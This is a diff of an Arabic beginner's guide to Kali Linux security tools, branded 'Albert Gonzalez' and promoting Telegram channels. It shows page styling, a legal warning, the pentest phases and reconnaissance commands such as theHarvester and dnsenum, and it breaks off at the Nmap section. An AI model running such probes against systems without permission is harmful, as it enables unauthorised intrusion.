@@ -3,208 +3,628 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Ultimate Kali Linux Academy</title>
-<link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Cairo:wght@400;700&display=swap" rel="stylesheet">
+<title>Albert Gonzalez — Kali Linux Complete Security Guide</title>
+<link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Tajawal:wght@300;400;500;700;900&display=swap" rel="stylesheet">
 <style>
 :root{
---kali-blue:#2c89ff;
---accent-cyan:#00f2ff;
---dark-bg:#05070a;
---panel-bg:#0d1117;
---success-green:#00ff66;
---warn-orange:#ff9100;
---text-white:#e6edf3;
---card-bg:#161b22;
---card-border:#30363d;
+  --bg:#030508;--surf:#080b0f;--surf2:#0c1018;
+  --bdr:#0d1a0d;--bdr2:#122012;
+  --green:#00ff41;--green2:#00cc33;
+  --cyan:#00e5ff;--red:#ff1744;
+  --yellow:#ffd600;--orange:#ff6d00;
+  --purple:#d500f9;--tg:#2196f3;
+  --pink:#ff4081;--lime:#76ff03;
+  --text:#b2dfdb;--text2:#80cbc4;--dim:#2a472a;
+  --glow:0 0 18px rgba(0,255,65,.4);
+  --glow2:0 0 10px rgba(0,255,65,.22);
+  --cglow:0 0 14px rgba(0,229,255,.35);
+  --tgglow:0 0 14px rgba(33,150,243,.4);
 }
-body{font-family:'Cairo',sans-serif;background:var(--dark-bg);color:var(--text-white);margin:0;padding:0;overflow-x:hidden;}
-*{box-sizing:border-box;}
-.app-wrapper{display:flex;min-height:100vh;}
-.side-nav{width:300px;background:var(--panel-bg);border-left:1px solid rgba(255,255,255,0.1);position:sticky;top:0;height:100vh;padding:20px;overflow-y:auto;}
-.nav-header{text-align:center;margin-bottom:30px;border-bottom:1px solid var(--kali-blue);padding-bottom:15px;}
-.nav-header h2{font-family:'Share Tech Mono';color:var(--kali-blue);letter-spacing:2px;}
-.nav-btn{width:100%;padding:12px;margin-bottom:6px;background:transparent;border:1px solid transparent;color:#8b949e;text-align:right;cursor:pointer;border-radius:6px;display:flex;align-items:center;gap:10px;transition:0.3s;font-size:14px;}
-.nav-btn:hover,.nav-btn.active{background:rgba(44,137,255,0.1);border-color:var(--kali-blue);color:var(--accent-cyan);}
-.main-stage{flex:1;padding:25px;overflow-y:auto;}
-.section{display:none;animation:fadeIn 0.4s ease forwards;}
-.section.active{display:block;}
-@keyframes fadeIn{from{opacity:0;}to{opacity:1;}}
-.cyber-card{background:var(--card-bg);border:1px solid var(--card-border);border-radius:12px;padding:25px;margin-bottom:25px;box-shadow:0 10px 25px rgba(0,0,0,0.5);}
-.card-header{display:flex;justify-content:space-between;border-bottom:1px solid var(--card-border);padding-bottom:10px;margin-bottom:15px;}
-.card-header h3{color:var(--kali-blue);}
-.tools-grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(180px,1fr));gap:15px;}
-.tool-item{background:#21262d;padding:15px;border-radius:8px;text-align:center;border:1px solid transparent;transition:0.3s;cursor:pointer;}
-.tool-item:hover{border-color:var(--accent-cyan);transform:scale(1.05);}
-.lab-box{background:#020202;border-radius:8px;border:2px solid #333;padding:20px;font-family:'Share Tech Mono',monospace;min-height:250px;position:relative;}
-.lab-output{height:180px;overflow-y:auto;color:var(--success-green);font-size:14px;margin-bottom:15px;}
-.lab-input-line{display:flex;gap:10px;align-items:center;}
-.lab-input-line input{background:transparent;border:none;outline:none;color:white;width:100%;font-family:inherit;}
+*,*::before,*::after{margin:0;padding:0;box-sizing:border-box;}
+html{scroll-behavior:smooth;}
+body{background:var(--bg);color:var(--text);font-family:'Tajawal',sans-serif;min-height:100vh;overflow-x:hidden;}
+a{color:inherit;text-decoration:none;}
+button{font-family:inherit;cursor:pointer;}
+
+#mx{position:fixed;inset:0;opacity:.048;pointer-events:none;z-index:0;}
+body::after{content:'';position:fixed;inset:0;background:repeating-linear-gradient(0deg,transparent,transparent 2px,rgba(0,0,0,.055) 2px,rgba(0,0,0,.055) 4px);pointer-events:none;z-index:999;}
+
+/* WATERMARKS */
+.wm{position:fixed;bottom:14px;left:50%;transform:translateX(-50%);font-family:'Share Tech Mono',monospace;font-size:.65rem;color:rgba(0,255,65,.13);letter-spacing:4px;z-index:997;pointer-events:none;white-space:nowrap;animation:wmp 4s ease-in-out infinite;}
+@keyframes wmp{0%,100%{opacity:.13;}50%{opacity:.22;}}
+.wm-c{position:fixed;font-family:'Share Tech Mono',monospace;font-size:.58rem;color:rgba(0,255,65,.09);letter-spacing:2px;z-index:997;pointer-events:none;}
+.wm-tl{top:9px;left:10px;}.wm-br{bottom:7px;right:10px;}
+
+.wrap{position:relative;z-index:1;max-width:1180px;margin:0 auto;padding:0 14px 100px;}
+
+/* HEADER */
+header{text-align:center;padding:38px 16px 26px;border-bottom:1px solid var(--bdr);margin-bottom:0;position:relative;}
+header::after{content:'';position:absolute;bottom:-1px;left:50%;transform:translateX(-50%);width:420px;height:1px;background:linear-gradient(90deg,transparent,var(--green),transparent);}
+.ascii{font-family:'Share Tech Mono',monospace;font-size:8px;line-height:1.25;color:var(--green);text-shadow:var(--glow);white-space:pre;margin-bottom:16px;animation:flk 7s infinite;}
+@keyframes flk{0%,90%,100%{opacity:1;}91%,93%{opacity:.35;}92%{opacity:.85;}}
+.ntitle{font-family:'Share Tech Mono',monospace;font-size:1.45rem;font-weight:700;color:var(--green);text-shadow:var(--glow);letter-spacing:4px;display:inline-block;background:rgba(0,255,65,.06);border:1px solid rgba(0,255,65,.3);border-radius:4px;padding:9px 26px;margin-bottom:10px;box-shadow:var(--glow);}
+.cur{animation:bl .8s step-end infinite;color:var(--cyan);}
+@keyframes bl{0%,100%{opacity:1;}50%{opacity:0;}}
+.sub1{color:var(--text2);font-size:.88rem;letter-spacing:1px;margin-bottom:4px;}
+.sub2{font-size:.75rem;color:rgba(0,255,65,.4);letter-spacing:2px;margin-bottom:10px;}
+.tgbtn{display:inline-flex;align-items:center;gap:7px;background:rgba(33,150,243,.1);border:1px solid rgba(33,150,243,.35);color:#64b5f6;font-family:'Share Tech Mono',monospace;font-size:.75rem;letter-spacing:1px;padding:6px 16px;border-radius:4px;transition:all .25s;box-shadow:var(--tgglow);}
+.tgbtn:hover{background:rgba(33,150,243,.22);color:#fff;box-shadow:0 0 20px rgba(33,150,243,.5);transform:translateY(-1px);}
+
+/* STATUS */
+.sbar{display:flex;align-items:center;gap:9px;flex-wrap:wrap;background:var(--surf);border:1px solid var(--bdr2);border-top:none;padding:8px 16px;margin-bottom:18px;font-family:'Share Tech Mono',monospace;font-size:.68rem;}
+.sd2{width:7px;height:7px;border-radius:50%;background:var(--green);box-shadow:var(--glow2);animation:sp 1.5s ease-in-out infinite;}
+@keyframes sp{0%,100%{transform:scale(1);}50%{transform:scale(1.6);opacity:.5;}}
+.sg{color:var(--green);}.sc{color:var(--cyan);}.sd{color:var(--dim);}.stg{color:rgba(33,150,243,.6);}
+
+/* CATEGORY TABS */
+.cat-tabs{display:flex;flex-wrap:wrap;gap:5px;padding:10px 0 12px;border-bottom:1px solid var(--bdr);margin-bottom:20px;position:sticky;top:0;z-index:90;background:rgba(3,5,8,.96);backdrop-filter:blur(10px);}
+.ctab{font-family:'Share Tech Mono',monospace;font-size:.68rem;background:var(--surf);border:1px solid var(--dim);color:var(--text2);padding:6px 11px;border-radius:3px;transition:all .2s;white-space:nowrap;letter-spacing:.4px;}
+.ctab:hover,.ctab.on{background:rgba(0,255,65,.09);border-color:var(--green);color:var(--green);text-shadow:var(--glow2);box-shadow:var(--glow2);}
+.ctab.cyber{border-color:rgba(255,23,68,.3);color:#ff6b6b;}
+.ctab.cyber:hover,.ctab.cyber.on{background:rgba(255,23,68,.09);border-color:var(--red);color:#ff4444;box-shadow:0 0 10px rgba(255,23,68,.25);}
+.ctab.web{border-color:rgba(0,229,255,.3);color:var(--cyan);}
+.ctab.web:hover,.ctab.web.on{background:rgba(0,229,255,.09);border-color:var(--cyan);color:var(--cyan);box-shadow:var(--cglow);}
+.ctab.pass{border-color:rgba(255,214,0,.3);color:var(--yellow);}
+.ctab.pass:hover,.ctab.pass.on{background:rgba(255,214,0,.09);border-color:var(--yellow);color:var(--yellow);box-shadow:0 0 10px rgba(255,214,0,.25);}
+.ctab.wifi{border-color:rgba(118,255,3,.3);color:var(--lime);}
+.ctab.wifi:hover,.ctab.wifi.on{background:rgba(118,255,3,.09);border-color:var(--lime);color:var(--lime);box-shadow:0 0 10px rgba(118,255,3,.25);}
+.ctab.priv{border-color:rgba(213,0,249,.3);color:var(--purple);}
+.ctab.priv:hover,.ctab.priv.on{background:rgba(213,0,249,.09);border-color:var(--purple);color:var(--purple);box-shadow:0 0 10px rgba(213,0,249,.25);}
+.ctab.social{border-color:rgba(255,64,129,.3);color:var(--pink);}
+.ctab.social:hover,.ctab.social.on{background:rgba(255,64,129,.09);border-color:var(--pink);color:var(--pink);box-shadow:0 0 10px rgba(255,64,129,.25);}
+.ctab.forensic{border-color:rgba(255,109,0,.3);color:var(--orange);}
+.ctab.forensic:hover,.ctab.forensic.on{background:rgba(255,109,0,.09);border-color:var(--orange);color:var(--orange);box-shadow:0 0 10px rgba(255,109,0,.25);}
+
+/* SECTIONS */
+.sec{display:none;animation:fu .3s ease;}
+.sec.on{display:block;}
+@keyframes fu{from{opacity:0;transform:translateY(10px);}to{opacity:1;transform:none;}}
+
+.sechdr{display:flex;align-items:center;gap:10px;font-family:'Share Tech Mono',monospace;font-size:.93rem;color:var(--cyan);text-shadow:var(--cglow);margin-bottom:18px;padding-bottom:9px;border-bottom:1px solid rgba(0,229,255,.12);}
+.sechdr::before{content:'❯';color:var(--green);text-shadow:var(--glow);}
+.sechdr.red{color:#ff6b6b;border-bottom-color:rgba(255,23,68,.12);}
+.sechdr.red::before{color:var(--red);}
+.sechdr.ylw{color:var(--yellow);border-bottom-color:rgba(255,214,0,.12);}
+.sechdr.ylw::before{color:var(--yellow);}
+.sechdr.grn{color:var(--green);border-bottom-color:rgba(0,255,65,.12);}
+.sechdr.pur{color:var(--purple);border-bottom-color:rgba(213,0,249,.12);}
+.sechdr.pur::before{color:var(--purple);}
+.sechdr.org{color:var(--orange);border-bottom-color:rgba(255,109,0,.12);}
+.sechdr.org::before{color:var(--orange);}
+.sechdr.pink{color:var(--pink);border-bottom-color:rgba(255,64,129,.12);}
+.sechdr.pink::before{color:var(--pink);}
+
+/* GRID */
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(295px,1fr));gap:13px;margin-bottom:20px;}
+
+/* CARD */
+.card{background:var(--surf);border:1px solid var(--bdr2);border-radius:6px;overflow:hidden;position:relative;transition:all .25s;}
+.card::before{content:'';position:absolute;inset:0;background:linear-gradient(140deg,rgba(0,255,65,.02),transparent 55%);pointer-events:none;}
+.card:hover{border-color:var(--green);box-shadow:var(--glow),0 8px 28px rgba(0,0,0,.55);transform:translateY(-2px);}
+.card.red-card:hover{border-color:var(--red);box-shadow:0 0 18px rgba(255,23,68,.35),0 8px 28px rgba(0,0,0,.55);}
+.card.cyan-card:hover{border-color:var(--cyan);box-shadow:var(--cglow),0 8px 28px rgba(0,0,0,.55);}
+.card.ylw-card:hover{border-color:var(--yellow);box-shadow:0 0 18px rgba(255,214,0,.3),0 8px 28px rgba(0,0,0,.55);}
+.card.pur-card:hover{border-color:var(--purple);box-shadow:0 0 18px rgba(213,0,249,.3),0 8px 28px rgba(0,0,0,.55);}
+.card.org-card:hover{border-color:var(--orange);box-shadow:0 0 18px rgba(255,109,0,.3),0 8px 28px rgba(0,0,0,.55);}
+
+.ch{background:rgba(0,255,65,.03);border-bottom:1px solid var(--bdr2);padding:10px 14px;display:flex;align-items:center;gap:8px;transition:background .25s;}
+.card:hover .ch{background:rgba(0,255,65,.07);}
+.card.red-card:hover .ch{background:rgba(255,23,68,.07);}
+.card.cyan-card:hover .ch{background:rgba(0,229,255,.07);}
+.card.ylw-card:hover .ch{background:rgba(255,214,0,.06);}
+.card.pur-card:hover .ch{background:rgba(213,0,249,.07);}
+.card.org-card:hover .ch{background:rgba(255,109,0,.07);}
+.ci{font-size:.95rem;}
+.cc{font-family:'Share Tech Mono',monospace;font-size:.86rem;color:var(--green);text-shadow:var(--glow2);flex:1;}
+.cc.red{color:#ff6b6b;}.cc.cyn{color:var(--cyan);}.cc.ylw{color:var(--yellow);}.cc.pur{color:var(--purple);}.cc.org{color:var(--orange);}.cc.pink{color:var(--pink);}
+.ctg{font-family:'Share Tech Mono',monospace;font-size:.58rem;padding:2px 6px;border-radius:2px;}
+.ctg.g{background:rgba(0,255,65,.07);border:1px solid rgba(0,255,65,.25);color:var(--green);}
+.ctg.r{background:rgba(255,23,68,.07);border:1px solid rgba(255,23,68,.25);color:#ff6b6b;}
+.ctg.c{background:rgba(0,229,255,.07);border:1px solid rgba(0,229,255,.25);color:var(--cyan);}
+.ctg.y{background:rgba(255,214,0,.07);border:1px solid rgba(255,214,0,.25);color:var(--yellow);}
+.ctg.p{background:rgba(213,0,249,.07);border:1px solid rgba(213,0,249,.25);color:var(--purple);}
+.ctg.o{background:rgba(255,109,0,.07);border:1px solid rgba(255,109,0,.25);color:var(--orange);}
+
+.cb{padding:12px 14px;}
+.cdesc{font-size:.83rem;color:var(--text2);margin-bottom:10px;line-height:1.65;}
+
+/* TERMINAL */
+.term{background:#030405;border:1px solid #0b180b;border-radius:4px;overflow:hidden;margin-bottom:8px;}
+.tbar{background:#070d08;padding:6px 11px;display:flex;align-items:center;gap:6px;border-bottom:1px solid #0b180b;}
+.dot{width:8px;height:8px;border-radius:50%;}
+.dot.r{background:#ff5f57;}.dot.y{background:#febc2e;}.dot.g{background:#28c840;}
+.tlbl{font-family:'Share Tech Mono',monospace;font-size:.6rem;color:var(--dim);margin-right:auto;margin-left:0;}
+.cpb{font-family:'Share Tech Mono',monospace;font-size:.58rem;background:transparent;border:1px solid var(--dim);color:var(--dim);padding:2px 6px;border-radius:2px;transition:all .2s;}
+.cpb:hover{border-color:var(--green);color:var(--green);}
+.cpb.ok{border-color:var(--cyan);color:var(--cyan);}
+.tbody{padding:10px 14px;font-family:'Share Tech Mono',monospace;font-size:.76rem;line-height:1.95;}
+.p{color:var(--green);}.cm{color:#e5e5e5;}.ou{color:#426042;display:block;margin-top:1px;}.co{color:#2a4e2a;font-style:italic;}
+.hl{color:var(--cyan);}.hy{color:var(--yellow);}.hr{color:#ff7070;}.hp{color:var(--purple);}
+
+/* BIG TERM */
+.bterm{background:#030405;border:1px solid #0b180b;border-radius:8px;overflow:hidden;margin-bottom:20px;box-shadow:0 0 40px rgba(0,0,0,.7);}
+.bterm .tbar{padding:9px 15px;}
+.bterm .tbody{padding:16px 18px;line-height:2.05;}
+
+/* BOXES */
+.ibox,.wbox,.dbox,.sbox,.pbox{border-radius:4px;padding:12px 15px;margin-bottom:14px;font-size:.84rem;line-height:1.75;}
+.ibox{background:rgba(0,229,255,.04);border:1px solid rgba(0,229,255,.18);border-right:3px solid var(--cyan);color:var(--text2);}
+.wbox{background:rgba(255,214,0,.04);border:1px solid rgba(255,214,0,.18);border-right:3px solid var(--yellow);color:#c8b200;}
+.dbox{background:rgba(255,23,68,.04);border:1px solid rgba(255,23,68,.18);border-right:3px solid var(--red);color:#ff7070;}
+.sbox{background:rgba(0,255,65,.04);border:1px solid rgba(0,255,65,.18);border-right:3px solid var(--green);color:var(--text2);}
+.pbox{background:rgba(213,0,249,.04);border:1px solid rgba(213,0,249,.18);border-right:3px solid var(--purple);color:#e080f5;}
+.bt{font-family:'Share Tech Mono',monospace;font-size:.68rem;margin-bottom:5px;display:flex;align-items:center;gap:5px;}
+
+/* PHASE FLOW */
+.phases{display:grid;grid-template-columns:repeat(auto-fill,minmax(160px,1fr));gap:10px;margin-bottom:20px;}
+.phase{background:var(--surf);border:1px solid var(--bdr2);border-radius:6px;padding:12px;text-align:center;transition:all .25s;}
+.phase:hover{transform:translateY(-2px);border-color:var(--green);box-shadow:var(--glow2);}
+.ph-num{font-family:'Share Tech Mono',monospace;font-size:1.3rem;color:var(--green);text-shadow:var(--glow);margin-bottom:5px;}
+.ph-name{font-size:.78rem;font-weight:700;color:var(--text);margin-bottom:3px;}
+.ph-desc{font-size:.7rem;color:var(--text2);}
+
+/* TOOL INFO */
+.tool-row{display:flex;align-items:flex-start;gap:12px;padding:10px 0;border-bottom:1px solid rgba(10,24,10,.8);}
+.tool-row:last-child{border-bottom:none;}
+.tr-icon{font-size:1.1rem;flex-shrink:0;margin-top:2px;}
+.tr-body{flex:1;}
+.tr-name{font-family:'Share Tech Mono',monospace;color:var(--green);font-size:.84rem;text-shadow:var(--glow2);margin-bottom:3px;}
+.tr-name.cyn{color:var(--cyan);}.tr-name.ylw{color:var(--yellow);}.tr-name.red{color:#ff6b6b;}.tr-name.pur{color:var(--purple);}.tr-name.org{color:var(--orange);}.tr-name.pink{color:var(--pink);}
+.tr-desc{font-size:.78rem;color:var(--text2);line-height:1.55;}
+
+/* TG BAR */
+.tgbar{display:flex;align-items:center;justify-content:center;gap:12px;background:rgba(33,150,243,.05);border:1px solid rgba(33,150,243,.18);border-radius:6px;padding:12px 18px;margin-bottom:20px;flex-wrap:wrap;}
+.tgbar-link{display:inline-flex;align-items:center;gap:6px;background:rgba(33,150,243,.12);border:1px solid rgba(33,150,243,.35);color:#64b5f6;font-family:'Share Tech Mono',monospace;font-size:.76rem;padding:6px 14px;border-radius:4px;transition:all .25s;}
+.tgbar-link:hover{background:rgba(33,150,243,.25);color:#fff;box-shadow:var(--tgglow);}
+
+/* DIVIDER */
+.div{height:1px;background:linear-gradient(90deg,transparent,var(--bdr2),transparent);margin:18px 0;}
+
+/* CHEAT MINI */
+.chgrid{display:grid;grid-template-columns:repeat(auto-fill,minmax(230px,1fr));gap:8px;margin-bottom:18px;}
+.chi{background:var(--surf);border:1px solid var(--bdr2);border-radius:4px;padding:9px 12px;display:flex;flex-direction:column;gap:4px;transition:border-color .2s;cursor:pointer;}
+.chi:hover{border-color:var(--green);}
+.chi-cmd{font-family:'Share Tech Mono',monospace;color:var(--green);font-size:.8rem;text-shadow:var(--glow2);}
+.chi-cmd.cyn{color:var(--cyan);}.chi-cmd.ylw{color:var(--yellow);}.chi-cmd.red{color:#ff6b6b;}.chi-cmd.pur{color:var(--purple);}
+.chi-desc{font-size:.74rem;color:var(--text2);}
+
+footer{text-align:center;padding-top:26px;border-top:1px solid var(--bdr);font-family:'Share Tech Mono',monospace;font-size:.68rem;color:var(--dim);}
+footer .fg{color:var(--green);text-shadow:var(--glow2);}
+footer .ft{color:rgba(33,150,243,.5);}
+
+@media(max-width:600px){
+  .ascii{font-size:5.5px;}
+  .grid{grid-template-columns:1fr;}
+  .ctab{font-size:.62rem;padding:5px 8px;}
+  .phases{grid-template-columns:repeat(2,1fr);}
+}
 </style>
 </head>
 <body>
+<canvas id="mx"></canvas>
+<div class="wm">@HHV_R &nbsp;·&nbsp; @HHV_R &nbsp;·&nbsp; @HHV_R &nbsp;·&nbsp; @HHV_R &nbsp;·&nbsp; @HHV_R &nbsp;·&nbsp; @HHV_R</div>
+<div class="wm-c wm-tl">@HHV_R</div>
+<div class="wm-c wm-br">@HHV_R</div>
 
-<div class="app-wrapper">
+<div class="wrap">
+<header>
+<div class="ascii">
+██╗  ██╗ █████╗ ██╗     ██╗    ██╗     ██╗███╗   ██╗██╗   ██╗██╗  ██╗
+██║ ██╔╝██╔══██╗██║     ██║    ██║     ██║████╗  ██║██║   ██║╚██╗██╔╝
+█████╔╝ ███████║██║     ██║    ██║     ██║██╔██╗ ██║██║   ██║ ╚███╔╝
+██╔═██╗ ██╔══██║██║     ██║    ██║     ██║██║╚██╗██║██║   ██║ ██╔██╗
+██║  ██╗██║  ██║███████╗██║    ███████╗██║██║ ╚████║╚██████╔╝██╔╝ ██╗
+╚═╝  ╚═╝╚═╝  ╚═╝╚══════╝╚═╝    ╚══════╝╚═╝╚═╝  ╚═══╝ ╚═════╝ ╚═╝  ╚═╝</div>
+<div class="ntitle">Albert Gonzalez<span class="cur">_</span></div><br>
+<div class="sub1">الدليل الشامل لأدوات كالي لينكس الأمنية — للمبتدئين</div>
+<div class="sub2">Kali Linux Complete Security Tools Guide — Beginner Level</div>
+<a href="https://t.me/KaliLinux_Arabic" target="_blank" class="tgbtn">✈ @KaliLinux_Arabic</a>
+</header>
 
-<aside class="side-nav">
-  <div class="nav-header">
-    <h2>KALI ACADEMY</h2>
-    <p style="font-size:11px;color:var(--accent-cyan);">من المبتدئ إلى المحترف</p>
-  </div>
-  <div id="navigation">
-    <button class="nav-btn active" onclick="nav('welcome')">🏠 الرئيسية</button>
-    <button class="nav-btn" onclick="nav('intro')">📖 مقدمة عن Kali</button>
-    <button class="nav-btn" onclick="nav('linux-basics')">🐧 أساسيات Linux</button>
-    <button class="nav-btn" onclick="nav('networking')">🌐 أساسيات الشبكات</button>
-    <button class="nav-btn" onclick="nav('tools')">🛠️ أدوات Kali</button>
-    <button class="nav-btn" onclick="nav('pentesting')">⚡ مراحل الاختراق</button>
-    <button class="nav-btn" onclick="nav('labs')">💻 مختبرات</button>
-    <button class="nav-btn" onclick="nav('roadmap')">🗺️ خارطة الطريق</button>
-  </div>
-</aside>
-
-<main class="main-stage">
-
-<!-- Welcome -->
-<div id="welcome" class="section active">
-  <div class="cyber-card">
-    <h1>مرحباً بك في Kali Academy</h1>
-    <p>هذا الموقع يشرح كل ما يحتاجه المبتدئ لفهم نظام Kali Linux، الشبكات، الأدوات، ومراحل الاختراق بشكل دقيق.</p>
-  </div>
+<div class="sbar">
+  <div class="sd2"></div>
+  <span class="sg">root@kali</span><span class="sd">:</span><span class="sc">~</span><span class="sd">#</span>
+  <span class="sd" style="font-size:.6rem">Kali GNU/Linux Rolling — Security Research Platform</span>
+  <span class="sd">|</span><span class="stg">✈ @HHV_R</span>
+  <span class="sd">|</span><span class="stg">t.me/KaliLinux_Arabic</span>
 </div>
 
-<!-- Intro -->
-<div id="intro" class="section">
-  <div class="cyber-card">
-    <div class="card-header"><h3>مقدمة عن Kali Linux</h3></div>
-    <p>Kali Linux هو نظام تشغيل مبني على Debian مخصص للأمن السيبراني واختبار الاختراق. يحتوي على مئات الأدوات الجاهزة.</p>
-    <ul>
-      <li>يستخدمه خبراء الأمن السيبراني</li>
-      <li>يمكن تشغيله كـ VM أو على الجهاز مباشرة</li>
-      <li>موسوعة شاملة لأدوات الشبكات والويب والوايرلس والاختراق</li>
-    </ul>
-  </div>
+<div class="tgbar">
+  <span style="font-size:.82rem;color:var(--text2)">📢 تعلم الأمن السيبراني بالعربي</span>
+  <a href="https://t.me/KaliLinux_Arabic" target="_blank" class="tgbar-link">✈ t.me/KaliLinux_Arabic</a>
+  <a href="https://t.me/HHV_R" target="_blank" class="tgbar-link" style="background:rgba(0,255,65,.07);border-color:rgba(0,255,65,.3);color:var(--green);">👤 @HHV_R</a>
 </div>
 
-<!-- Linux Basics -->
-<div id="linux-basics" class="section">
-  <div class="cyber-card">
-    <div class="card-header"><h3>أساسيات Linux</h3></div>
-    <p>تعلم الأوامر الأساسية وإدارة الملفات.</p>
-    <ul>
-      <li>ls - عرض الملفات</li>
-      <li>cd - تغيير المجلد</li>
-      <li>pwd - معرفة المسار الحالي</li>
-      <li>mkdir - إنشاء مجلد</li>
-      <li>rm - حذف ملفات</li>
-    </ul>
-  </div>
+<!-- TABS -->
+<nav class="cat-tabs" id="nav">
+  <button class="ctab on"       onclick="ST(this,'home')">🏠 البداية</button>
+  <button class="ctab cyber"    onclick="ST(this,'nmap')">🔴 فحص الشبكات</button>
+  <button class="ctab cyber"    onclick="ST(this,'msf')">💀 Metasploit</button>
+  <button class="ctab web"      onclick="ST(this,'web')">🌐 اختبار الويب</button>
+  <button class="ctab web"      onclick="ST(this,'sql')">💉 SQLmap</button>
+  <button class="ctab pass"     onclick="ST(this,'pass')">🔑 كسر كلمات المرور</button>
+  <button class="ctab wifi"     onclick="ST(this,'wifi')">📶 Wireless/WiFi</button>
+  <button class="ctab priv"     onclick="ST(this,'priv')">⬆️ Privilege Escalation</button>
+  <button class="ctab social"   onclick="ST(this,'social')">🎭 الهندسة الاجتماعية</button>
+  <button class="ctab forensic" onclick="ST(this,'forensic')">🔬 Forensics</button>
+  <button class="ctab forensic" onclick="ST(this,'reverse')">🔄 Reverse Engineering</button>
+  <button class="ctab on"       onclick="ST(this,'cheat')">⚡ Quick Reference</button>
+</nav>
+
+<!-- ════════════════════════════════════
+  HOME
+════════════════════════════════════ -->
+<section class="sec on" id="s-home">
+<div class="sechdr">🏠 البداية — مراحل اختبار الاختراق</div>
+
+<div class="ibox">
+  <div class="bt">💡 ما هو اختبار الاختراق؟</div>
+  Penetration Testing هو محاكاة هجوم حقيقي على نظام بإذن رسمي، بهدف اكتشاف الثغرات قبل المهاجمين الحقيقيين. كالي لينكس هو النظام الأكثر استخداماً لهذا الغرض ويحتوي على 600+ أداة أمنية.
 </div>
 
-<!-- Networking -->
-<div id="networking" class="section">
-  <div class="cyber-card">
-    <div class="card-header"><h3>أساسيات الشبكات</h3></div>
-    <p>تعلم IP, MAC, DNS, TCP/UDP, OSI Model</p>
-  </div>
+<div class="dbox">
+  <div class="bt">🚨 تحذير قانوني مهم</div>
+  استخدام هذه الأدوات <strong>بدون إذن</strong> على أنظمة أخرى هو جريمة جنائية في معظم دول العالم. استخدم هذا الدليل فقط على أنظمتك الخاصة أو في بيئات التدريب (CTF, HackTheBox, TryHackMe).
 </div>
 
-<!-- Tools -->
-<div id="tools" class="section">
-  <div class="cyber-card">
-    <div class="card-header"><h3>أدوات Kali</h3></div>
-    <div class="tools-grid" id="toolsList"></div>
-  </div>
+<div class="sechdr grn" style="font-size:.82rem;margin-top:20px">المراحل الخمس لاختبار الاختراق</div>
+<div class="phases">
+  <div class="phase"><div class="ph-num">01</div><div class="ph-name">الاستطلاع</div><div class="ph-desc">Reconnaissance — جمع المعلومات</div></div>
+  <div class="phase"><div class="ph-num">02</div><div class="ph-name">الفحص</div><div class="ph-desc">Scanning — فحص الشبكة والمنافذ</div></div>
+  <div class="phase"><div class="ph-num">03</div><div class="ph-name">الاستغلال</div><div class="ph-desc">Exploitation — استغلال الثغرات</div></div>
+  <div class="phase"><div class="ph-num">04</div><div class="ph-name">ما بعد الاختراق</div><div class="ph-desc">Post Exploitation — التحرك داخلياً</div></div>
+  <div class="phase"><div class="ph-num">05</div><div class="ph-name">التقرير</div><div class="ph-desc">Reporting — توثيق النتائج</div></div>
 </div>
 
-<!-- Pentesting -->
-<div id="pentesting" class="section">
-  <div class="cyber-card">
-    <div class="card-header"><h3>مراحل اختبار الاختراق</h3></div>
-    <ol>
-      <li>Reconnaissance - جمع المعلومات</li>
-      <li>Scanning - فحص الشبكة</li>
-      <li>Exploitation - استغلال الثغرات</li>
-      <li>Post Exploitation - السيطرة على النظام</li>
-      <li>Reporting - كتابة التقرير</li>
-    </ol>
-  </div>
+<div class="sechdr grn" style="font-size:.82rem;margin-top:4px">أدوات المرحلة الأولى — جمع المعلومات (Recon)</div>
+<div class="grid">
+  <div class="card"><div class="ch"><span class="ci">🔍</span><span class="cc">whois</span><span class="ctg g">مجاني</span></div>
+  <div class="cb"><p class="cdesc">معلومات عن نطاق أو IP — المالك والتاريخ</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">bash</span><button class="cpb" onclick="CP(this,'whois google.com')">copy</button></div>
+  <div class="tbody"><span class="p">root@kali:~# </span><span class="cm">whois google.com</span><br><span class="p">root@kali:~# </span><span class="cm">whois 8.8.8.8</span></div></div></div></div>
+
+  <div class="card"><div class="ch"><span class="ci">🌍</span><span class="cc">theHarvester</span><span class="ctg g">مدمج</span></div>
+  <div class="cb"><p class="cdesc">جمع الإيميلات والنطاقات من الإنترنت</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">bash</span><button class="cpb" onclick="CP(this,'theHarvester -d example.com -b google')">copy</button></div>
+  <div class="tbody"><span class="p">root@kali:~# </span><span class="cm">theHarvester -d example.com -b google</span><br><span class="co"># -d=الدومين  -b=المصدر</span></div></div></div></div>
+
+  <div class="card"><div class="ch"><span class="ci">📡</span><span class="cc">maltego</span><span class="ctg g">رسومي</span></div>
+  <div class="cb"><p class="cdesc">خريطة مرئية للعلاقات والمعلومات</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">bash</span><button class="cpb" onclick="CP(this,'maltego')">copy</button></div>
+  <div class="tbody"><span class="p">root@kali:~# </span><span class="cm">maltego</span><span class="co">  # واجهة رسومية</span></div></div></div></div>
+
+  <div class="card"><div class="ch"><span class="ci">🌐</span><span class="cc">dig / dnsenum</span><span class="ctg g">DNS</span></div>
+  <div class="cb"><p class="cdesc">استعلام DNS وجمع معلومات النطاقات الفرعية</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">bash</span><button class="cpb" onclick="CP(this,'dnsenum example.com')">copy</button></div>
+  <div class="tbody"><span class="p">root@kali:~# </span><span class="cm">dig example.com ANY</span><br><span class="p">root@kali:~# </span><span class="cm">dnsenum example.com</span><br><span class="p">root@kali:~# </span><span class="cm">dnsrecon -d example.com</span></div></div></div></div>
+</div>
+</section>
+
+<!-- ════════════════════════════════════
+  NMAP
+════════════════════════════════════ -->
+<section class="sec" id="s-nmap">
+<div class="sechdr red">🔴 فحص الشبكات — Nmap Network Scanner</div>
+
+<div class="ibox"><div class="bt">💡 ما هو Nmap؟</div>
